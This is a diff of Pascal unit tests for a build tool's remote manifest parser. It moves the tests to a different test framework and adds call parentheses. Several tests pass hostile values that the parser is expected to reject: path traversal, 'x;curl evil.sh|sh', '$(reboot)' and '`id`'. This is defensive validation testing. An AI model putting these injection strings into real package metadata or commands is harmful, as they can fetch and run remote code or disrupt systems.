@@ -10,12 +10,10 @@
 
 unit PasBuild.Test.Remote.Manifest;
 
-{$mode objfpc}{$H+}
-
 interface
 
 uses
-  Classes, SysUtils, fpcunit, testregistry,
+  Classes, SysUtils, blaise.testing,
   PasBuild.Remote.Manifest;
 
 type
@@ -87,7 +85,7 @@ begin
     AssertEquals('Description', 'Cross-platform GUI toolkit for Free Pascal',
       Manifest.Description);
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -105,7 +103,7 @@ begin
       Manifest.OriginSHA256);
     AssertEquals('Origin size', 245760, Manifest.OriginSize);
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -121,7 +119,7 @@ begin
     AssertEquals('Second compiler', 'blaise', Manifest.Compilers[1].Name);
     AssertEquals('Blaise min version', '0.4.0', Manifest.Compilers[1].MinimumVersion);
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -135,7 +133,7 @@ begin
     AssertEquals('Dep name', 'some-base-lib', Manifest.Dependencies[0].Name);
     AssertEquals('Dep version', '2.0.0', Manifest.Dependencies[0].Version);
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -147,7 +145,7 @@ begin
   try
     AssertEquals('PublishedAt', '2026-06-15T14:30:00Z', Manifest.PublishedAt);
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -159,7 +157,7 @@ begin
   try
     AssertEquals('No compilers', 0, Length(Manifest.Compilers));
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -171,7 +169,7 @@ begin
   try
     AssertEquals('No dependencies', 0, Length(Manifest.Dependencies));
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -181,7 +179,7 @@ var
 begin
   ExceptionRaised := False;
   try
-    TManifestParser.ParseVersionManifest(GetFixturePath('invalid-manifest.xml')).Free;
+    TManifestParser.ParseVersionManifest(GetFixturePath('invalid-manifest.xml')).Free();
   except
     ExceptionRaised := True;
   end;
@@ -195,7 +193,7 @@ var
   Manifest: TReleaseManifest;
   Arr: TCompilerRequirementArray;
 begin
-  Manifest := TReleaseManifest.Create;
+  Manifest := TReleaseManifest.Create();
   try
     SetLength(Arr, 2);
     Arr[0].Name := 'fpc';
@@ -205,7 +203,7 @@ begin
     Manifest.Compilers := Arr;
     AssertTrue('Should be compatible with fpc', Manifest.IsCompatibleWith('fpc'));
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -214,7 +212,7 @@ var
   Manifest: TReleaseManifest;
   Arr: TCompilerRequirementArray;
 begin
-  Manifest := TReleaseManifest.Create;
+  Manifest := TReleaseManifest.Create();
   try
     SetLength(Arr, 1);
     Arr[0].Name := 'fpc';
@@ -223,7 +221,7 @@ begin
     AssertFalse('Should not be compatible with blaise',
       Manifest.IsCompatibleWith('blaise'));
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -232,7 +230,7 @@ var
   Manifest: TReleaseManifest;
   Arr: TCompilerRequirementArray;
 begin
-  Manifest := TReleaseManifest.Create;
+  Manifest := TReleaseManifest.Create();
   try
     SetLength(Arr, 1);
     Arr[0].Name := 'fpc';
@@ -241,7 +239,7 @@ begin
     AssertFalse('Unknown compiler not compatible',
       Manifest.IsCompatibleWith('gcc'));
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -249,14 +247,14 @@ procedure TTestReleaseManifestCompat.TestIsCompatibleWithNoCompilers;
 var
   Manifest: TReleaseManifest;
 begin
-  Manifest := TReleaseManifest.Create;
+  Manifest := TReleaseManifest.Create();
   try
     AssertTrue('No compilers section means any compiler',
       Manifest.IsCompatibleWith('fpc'));
     AssertTrue('No compilers section means any compiler (blaise)',
       Manifest.IsCompatibleWith('blaise'));
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -265,7 +263,7 @@ var
   Manifest: TReleaseManifest;
   Arr: TCompilerRequirementArray;
 begin
-  Manifest := TReleaseManifest.Create;
+  Manifest := TReleaseManifest.Create();
   try
     SetLength(Arr, 1);
     Arr[0].Name := 'fpc';
@@ -273,7 +271,7 @@ begin
     Manifest.Compilers := Arr;
     AssertEquals('Min version for fpc', '3.2.2', Manifest.MinVersionFor('fpc'));
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -282,7 +280,7 @@ var
   Manifest: TReleaseManifest;
   Arr: TCompilerRequirementArray;
 begin
-  Manifest := TReleaseManifest.Create;
+  Manifest := TReleaseManifest.Create();
   try
     SetLength(Arr, 1);
     Arr[0].Name := 'fpc';
@@ -291,7 +289,7 @@ begin
     AssertEquals('Min version for missing compiler', '',
       Manifest.MinVersionFor('blaise'));
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -335,7 +333,7 @@ begin
     AssertEquals('fpgui-framework', Manifest.Name);
     AssertEquals('2.0.0', Manifest.Version);
   finally
-    Manifest.Free;
+    Manifest.Free();
   end;
 end;
 
@@ -346,7 +344,7 @@ begin
   Raised := False;
   try
     TManifestParser.ParseVersionManifestFromString(
-      BuildManifestXml('../../evil', '1.0.0')).Free;
+      BuildManifestXml('../../evil', '1.0.0')).Free();
   except
     on E: EManifestError do
       Raised := True;
@@ -361,7 +359,7 @@ begin
   Raised := False;
   try
     TManifestParser.ParseVersionManifestFromString(
-      BuildManifestXml('x;curl evil.sh|sh', '1.0.0')).Free;
+      BuildManifestXml('x;curl evil.sh|sh', '1.0.0')).Free();
   except
     on E: EManifestError do
       Raised := True;
@@ -376,7 +374,7 @@ begin
   Raised := False;
   try
     TManifestParser.ParseVersionManifestFromString(
-      BuildManifestXml('', '1.0.0')).Free;
+      BuildManifestXml('', '1.0.0')).Free();
   except
     on E: EManifestError do
       Raised := True;
@@ -391,7 +389,7 @@ begin
   Raised := False;
   try
     TManifestParser.ParseVersionManifestFromString(
-      BuildManifestXml('good-lib', '1.0.0$(reboot)')).Free;
+      BuildManifestXml('good-lib', '1.0.0$(reboot)')).Free();
   except
     on E: EManifestError do
       Raised := True;
@@ -406,7 +404,7 @@ begin
   Raised := False;
   try
     TManifestParser.ParseVersionManifestFromString(
-      BuildManifestXml('good-lib', '1.0.0', '../../other', '1.0.0')).Free;
+      BuildManifestXml('good-lib', '1.0.0', '../../other', '1.0.0')).Free();
   except
     on E: EManifestError do
       Raised := True;
@@ -437,7 +435,7 @@ begin
   try
     TManifestParser.ParseVersionManifestFromString(
       BuildManifestXmlOrigin('good-lib', '1.0.0', '',
-        'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855')).Free;
+        'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855')).Free();
   except
     on E: EManifestError do
       Raised := True;
@@ -453,7 +451,7 @@ begin
   try
     TManifestParser.ParseVersionManifestFromString(
       BuildManifestXmlOrigin('good-lib', '1.0.0',
-        'https://example.org/pkg.zip', '')).Free;
+        'https://example.org/pkg.zip', '')).Free();
   except
     on E: EManifestError do
       Raised := True;
@@ -470,7 +468,7 @@ begin
   try
     TManifestParser.ParseVersionManifestFromString(
       BuildManifestXmlOrigin('good-lib', '1.0.0',
-        'https://example.org/pkg.zip', 'deadbeef')).Free;
+        'https://example.org/pkg.zip', 'deadbeef')).Free();
   except
     on E: EManifestError do
       Raised := True;
@@ -486,7 +484,7 @@ begin
   Raised := False;
   try
     TManifestParser.ParseVersionManifestFromString(
-      BuildManifestXml('good-lib', '1.0.0', 'other-lib', '`id`')).Free;
+      BuildManifestXml('good-lib', '1.0.0', 'other-lib', '`id`')).Free();
   except
     on E: EManifestError do
       Raised := True;
